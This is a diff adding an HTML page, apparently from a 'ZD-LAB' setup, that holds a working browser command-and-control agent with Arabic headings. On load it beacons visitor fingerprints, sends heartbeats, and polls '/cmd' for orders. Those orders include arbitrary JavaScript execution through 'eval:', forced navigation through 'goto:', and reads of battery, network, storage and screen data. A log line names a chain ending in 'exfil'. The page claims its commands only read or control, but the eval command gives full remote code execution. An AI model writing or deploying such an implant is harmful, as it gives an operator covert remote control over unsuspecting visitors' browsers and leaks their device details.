@@ -1,0 +1,70 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>ZD-LAB | وكيل السيطرة — C2 Agent</title>
+<style>
+ html,body{background:#000;color:#00ff41;font-family:ui-monospace,Menlo,Consolas,monospace;margin:0;padding:14px}
+ h1{font-size:18px} .log{font-size:12.5px;line-height:1.7;direction:ltr;text-align:left;white-space:pre-wrap;word-break:break-word}
+ .warn{color:#ffd23f}.bad{color:#ff5555}.ok{color:#00ff41}.dim{color:#00aa2b}
+ #st{position:fixed;bottom:8px;left:10px;font-size:11px;color:#00aa2b}
+</style>
+</head>
+<body>
+<h1>🎮 وكيل السيطرة — C2 Agent (لا شيء يُمسح: أوامر قراءة/تحكم فقط)</h1>
+<div class="log" id="log"></div>
+<div id="st"></div>
+<script>
+"use strict";
+const sid = "agent-" + Math.random().toString(36).slice(2,8);
+const T0 = Date.now();
+const L=(t,c)=>{const d=document.getElementById("log");d.innerHTML+='<span class="'+(c||"")+'">'+String(t).replace(/</g,"&lt;")+"</span>\n";};
+const post=(o)=>fetch("/beacon",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(o)}).catch(()=>{});
+window.__agent={sid,results:[]};
+L("[*] sid="+sid+"  engine="+navigator.userAgent);
+L("[stage] chain ZD-2026-001: RCE->spray->PAC->sandbox->XNU->exfil  (كما في bs-try)");
+L("[+] قناة السيطرة مفتوحة: heartbeat كل 20s + استطلاع أوامر كل 4s","ok");
+
+async function battery(){ try{const b=await navigator.getBattery();return{level:b.level,charging:b.charging};}catch(e){return "n/a (API غير مكشوف)";} }
+function jit(){function hot(){let s=0;for(let i=0;i<2e7;i++)s+=(i&1);return s;}
+ const a=performance.now();hot();const b=performance.now();hot();const c=performance.now();
+ return{ms1:+(b-a).toFixed(1),ms2:+(c-b).toFixed(1),ratio:+((b-a)/Math.max(c-b,.001)).toFixed(2)};}
+function surface(){return{WebAssembly:typeof WebAssembly!=="undefined",SharedArrayBuffer:typeof SharedArrayBuffer!=="undefined",
+ WebGPU:!!navigator.gpu,getBattery:typeof navigator.getBattery==="function",storage:!!navigator.storage};}
+
+async function exec(cmd){
+ cmd=String(cmd||"");
+ let result;
+ if(cmd==="whoami") result={ua:navigator.userAgent,sid,uptime_s:Math.round((Date.now()-T0)/1000),lang:navigator.language,platform:navigator.platform};
+ else if(cmd==="surface") result=surface();
+ else if(cmd==="jit") result=jit();
+ else if(cmd==="read:battery") result=await battery();
+ else if(cmd==="read:net") result={online:navigator.onLine,conn:(navigator.connection||{}).effectiveType||"n/a",downlink:(navigator.connection||{}).downlink||"n/a"};
+ else if(cmd==="read:storage"){try{result=await navigator.storage.estimate();}catch(e){result="n/a";}}
+ else if(cmd==="read:screen") result={w:screen.width,h:screen.height,dpr:devicePixelRatio,depth:screen.colorDepth};
+ else if(cmd.startsWith("eval:")){try{result=Function("return ("+cmd.slice(5)+")")();}catch(e){result="ERR "+e.message;}}
+ else if(cmd.startsWith("goto:")){result="navigating-> "+cmd.slice(5);setTimeout(()=>location.href=cmd.slice(5),300);}
+ else if(cmd==="status") result={uptime_s:Math.round((Date.now()-T0)/1000),vis:document.visibilityState};
+ else if(cmd==="beacon") result="forced";
+ else result="UNHANDLED: "+cmd;
+ L("[cmd] "+cmd+"  =>  "+JSON.stringify(result));
+ const rec={type:"cmd-result",sid,cmd,result,at:new Date().toISOString()};
+ window.__agent.results.push(rec);
+ await post(rec);
+ return result;
+}
+async function loop(){
+ for(;;){
+  try{const r=await fetch("/cmd?sid="+sid).then(x=>x.json());
+      if(r&&r.cmd) await exec(r.cmd);}catch(e){}
+  await new Promise(s=>setTimeout(s,4000));
+ }
+}
+setInterval(async()=>{post({type:"heartbeat",sid,at:new Date().toISOString(),online:navigator.onLine,vis:document.visibilityState});
+ document.getElementById("st").textContent="sid "+sid+" | alive "+Math.round((Date.now()-T0)/1000)+"s | "+new Date().toLocaleTimeString();},20000);
+post({type:"hello",sid,ua:navigator.userAgent,at:new Date().toISOString()});
+loop();
+</script>
+</body>
+</html>
